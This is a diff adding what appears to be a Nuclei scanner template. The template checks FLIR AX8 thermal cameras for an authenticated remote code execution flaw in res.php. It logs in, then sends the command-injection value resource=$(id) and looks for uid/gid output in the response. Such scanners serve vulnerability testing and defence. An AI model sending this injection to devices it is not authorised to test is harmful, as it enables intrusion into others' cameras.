@@ -1,0 +1,50 @@
+id: flir-ax8-rce
+info:
+  name: FLIR-AX8 res.php - Remote Code Execution
+  severity: critical
+  tags:
+  - flir-ax8
+  - rce
+  - exploitdb
+  - iot
+  - sensor
+  - authenticated
+  - vuln
+requests:
+- raw:
+  - 'POST /login/dologin HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    user_name={{username}}&user_password={{password}}
+
+    '
+  - 'POST /res.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    action=node&resource=$(id)
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    dsl:
+    - contains_all(to_lower(header_1), 'text/html','phpsessid','showcameraid')
+    - contains(body_1, 'success')
+    - status_code_1 == 200 && status_code_2 == 200
+    condition: and
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - uid=([0-9(a-z)]+) gid=([0-9(a-z)]+)
+  - type: status
+    status:
+    - 200
